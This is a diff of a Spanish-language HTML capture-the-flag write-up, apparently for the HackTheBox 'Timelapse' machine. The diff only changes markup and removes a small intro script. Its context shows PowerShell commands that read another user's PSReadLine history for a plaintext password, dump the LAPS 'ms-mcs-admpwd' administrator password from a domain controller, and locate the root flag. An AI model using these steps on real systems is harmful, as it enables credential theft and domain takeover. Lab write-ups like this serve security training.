@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -329,7 +328,7 @@ PS C:\Users\legacyy\Documents></span>
 <br><h3 class="post-title">Shell - svc_deploy</h3><br>
 
 <p class="plain-text">Una de las cosas a probar el el historial de powershell que siempre tiene la misma ruta, al leerla encontramos credenciales en texto claro de el usuario <code class="language-plaintext highlighter-rouge">svc_deploy</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\legacyy\Documents> </span><span class="am">type </span><span class="p">C:\Users\legacyy\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt  
 whoami
 ipconfig /all
@@ -345,7 +344,7 @@ PS C:\Users\legacyy\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando la información del usuario svc_deploy podemos ver que es parte del grupo <code class="language-plaintext highlighter-rouge">Remote Management Users</code> por lo que deberia poder conectarse a winrm</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\legacyy\Documents> </span><span class="am">Get-ADPrincipalGroupMembership </span><span class="p">svc_deploy | </span><span class="am">Select </span><span class="p">Name  
 
 Name
@@ -370,7 +369,7 @@ PS C:\Users\svc_deploy\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Repasemos de nuevo, el usuario en el que estamos actualmente también es parte del grupo <code class="language-plaintext highlighter-rouge">LAPS_Readers</code>, Laps muchas veces permite en los ordenadores del dominio a usuarios leer contraseñas de Administradores dependiendo los permisos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\legacyy\Documents> </span><span class="am">Get-ADPrincipalGroupMembership </span><span class="p">svc_deploy | </span><span class="am">Select </span><span class="p">Name  
 
 Name
@@ -383,7 +382,7 @@ PS C:\Users\legacyy\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para obtener la contraseña de Administrator basta con leer del equipo DC01 del directorio activo la propiedad <code class="language-plaintext highlighter-rouge">ms-mcs-admpwd</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_deploy\Documents> </span><span class="am">Get-ADComputer </span><span class="p">DC01 </span><span class="c1">-Property </span><span class="az">'ms-mcs-admpwd'</span><span class="p">  
 
 DistinguishedName : CN=DC01,OU=Domain Controllers,DC=timelapse,DC=htb
@@ -419,7 +418,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Desde el directorio <code class="language-plaintext highlighter-rouge">C:\Users</code> buscamos de manera recursiva el root.txt, esta en el escritorio de TRX, asi que podemos simplemente leerlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users> </span><span class="am">dir </span><span class="c1">-recurse </span><span class="p">root.txt
 
     Directory: C:\Users\TRX\Desktop
